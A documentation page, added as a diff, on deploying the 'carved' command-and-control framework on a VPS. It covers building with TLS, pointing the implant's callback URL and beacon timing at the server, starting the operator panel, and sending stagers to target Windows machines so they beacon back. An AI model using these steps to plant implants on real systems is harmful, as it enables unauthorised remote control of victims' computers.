@@ -1,0 +1,221 @@
+---
+title: "Deploy carved on a remote VPS with TLS"
+description: "Set up carved on a remote Linux VPS using setup.sh to install all build dependencies, then build with TLS and start the server for production use."
+---
+
+Running carved on a remote VPS gives you a stable public IP for implant callbacks and lets you operate from any machine with a browser. The automated `setup.sh` script installs every build dependency on a fresh Debian or Ubuntu host, so you can go from a bare VPS to a running C2 server in a single session. Two deployment paths are available depending on whether you want to build on the VPS or on a local machine.
+
+<Tabs>
+
+<Tab title="Option A: Build remotely (recommended)">
+
+Building directly on the VPS is the simplest path. The encryption key, server URL, and TLS certificate are all generated on the same machine that will run the server, so no files need to be transferred manually.
+
+<Steps>
+
+<Step title="Spin up a VPS">
+
+Provision an Ubuntu or Debian VPS from any provider (Vultr, DigitalOcean, Linode, etc.). Note the **public IP address** — you will enter it when prompted by `build.sh`.
+
+</Step>
+
+<Step title="SSH in and upload the repository">
+
+```bash
+ssh root@YOUR_VPS_IP
+```
+
+Clone or upload the carved repository to the VPS:
+
+```bash
+git clone https://github.com/carved4/carved.git
+cd carved
+```
+
+</Step>
+
+<Step title="Run the setup script">
+
+`setup.sh` must be run as root. It detects your package manager (apt, pacman, apk, or dnf) and installs Go, Rust, Zig, Nim, mingw-w64, and all other build dependencies automatically.
+
+```bash
+chmod +x setup.sh
+./setup.sh
+```
+
+After it completes, restart your shell or source your profile so that newly installed tools (Go, Rust, Nim) are on `PATH`:
+
+```bash
+source ~/.profile
+```
+
+</Step>
+
+<Step title="Build the framework">
+
+Run the build script and enter your VPS IP when prompted:
+
+```bash
+./build.sh
+```
+
+When the prompts appear:
+
+```
+Enter C2 server IP [127.0.0.1]: YOUR_VPS_IP
+Enter C2 listener port (only change if u want) [8443]: 8443
+Enable TLS? [Y/n]: Y
+```
+
+Entering a public IP with TLS enabled causes the script to generate a self-signed certificate for that IP and embed `https://YOUR_VPS_IP:8443/` as the implant's callback URL.
+
+<Warning>
+Stagers and the implant will make HTTPS requests to a self-signed certificate. Security tools and browsers will show certificate warnings. You may need to pass `-k` or equivalent flags when testing connectivity with `curl`. The implant itself accepts the self-signed cert because the connection is validated by the embedded AES-256-GCM key, not the TLS certificate chain.
+</Warning>
+
+</Step>
+
+<Step title="Start the server">
+
+Move into the `build/` directory so the server can find `server.crt`, `server.key`, `BOFs/`, and `payloads/` relative to its working directory:
+
+```bash
+cd build
+./server -port 9000 -listener 8443
+```
+
+On a successful start you will see:
+
+```
+[+] server started successfully
+
+    web panel: http://0.0.0.0:9000
+    API:       http://0.0.0.0:9000/api
+    C2:        http://0.0.0.0:8443
+
+    access via your public IP or hostname
+    login: <randomly_generated_user> / <randomly_generated_password>
+```
+
+<Note>
+Credentials are **randomly generated on every server start**. There is no way to recover them after the fact — copy the login line from the console before closing your terminal.
+</Note>
+
+</Step>
+
+<Step title="Access the web panel">
+
+Open a browser and navigate to:
+
+```
+http://YOUR_VPS_IP:9000
+```
+
+Log in with the credentials printed in the previous step. Deploy one of the stagers from `build/payloads/` to a target Windows x64 machine and it will beacon back through port 8443.
+
+</Step>
+
+</Steps>
+
+</Tab>
+
+<Tab title="Option B: Build locally, transfer to VPS">
+
+Use this path if you have a local Linux build machine and prefer to keep the VPS lean — only the compiled binaries land on the server, not the full toolchain or source code.
+
+<Steps>
+
+<Step title="Configure the implant for your VPS">
+
+Before building, open `implant/cmd/main.go` and set `ServerURL` to point at your VPS. If you plan to use TLS, use `https://`:
+
+```go
+// implant/cmd/main.go
+ServerURL = "https://YOUR_VPS_IP:8443/"
+```
+
+You can also adjust the beacon interval and jitter here:
+
+```go
+Sleep  = 5   // seconds
+Jitter = 10  // percent
+```
+
+</Step>
+
+<Step title="Build locally with TLS enabled">
+
+Run `build.sh` on your local machine. Enter the VPS public IP when prompted and enable TLS so the certificate is generated for that address:
+
+```bash
+./build.sh
+```
+
+```
+Enter C2 server IP [127.0.0.1]: YOUR_VPS_IP
+Enable TLS? [Y/n]: Y
+```
+
+The `build/` directory will contain the compiled server, implant, stagers, TLS certificate and key, and the `payloads/` subdirectory.
+
+<Warning>
+The TLS certificate generated during the build is self-signed and tied to the IP you entered. Browsers and some tools will display security warnings when connecting to the web panel or C2 listener.
+</Warning>
+
+</Step>
+
+<Step title="Transfer build artifacts to the VPS">
+
+Copy the `build/` directory and the `BOFs/` directory to the VPS. The server requires `BOFs/` to be present in its working directory:
+
+```bash
+scp -r build/ root@YOUR_VPS_IP:/opt/carved/
+scp -r BOFs/ root@YOUR_VPS_IP:/opt/carved/
+```
+
+</Step>
+
+<Step title="SSH in and start the server">
+
+```bash
+ssh root@YOUR_VPS_IP
+cd /opt/carved/build
+./server -port 9000 -listener 8443
+```
+
+The server checks for `server.crt` and `server.key` in the working directory at startup. If both files are present it starts the web panel and API over HTTPS automatically.
+
+On a successful start you will see:
+
+```
+[+] server started successfully
+
+    web panel: http://0.0.0.0:9000
+    API:       http://0.0.0.0:9000/api
+    C2:        http://0.0.0.0:8443
+
+    access via your public IP or hostname
+    login: <randomly_generated_user> / <randomly_generated_password>
+```
+
+<Note>
+Credentials are **randomly generated on every server start**. Copy the login line from the console — it is not stored in the database or any config file.
+</Note>
+
+</Step>
+
+<Step title="Access the web panel">
+
+```
+http://YOUR_VPS_IP:9000
+```
+
+Deploy a stager from `build/payloads/` to your target Windows machine. Once it runs, the implant will beacon back to `https://YOUR_VPS_IP:8443/` and appear in the web panel.
+
+</Step>
+
+</Steps>
+
+</Tab>
+
+</Tabs>
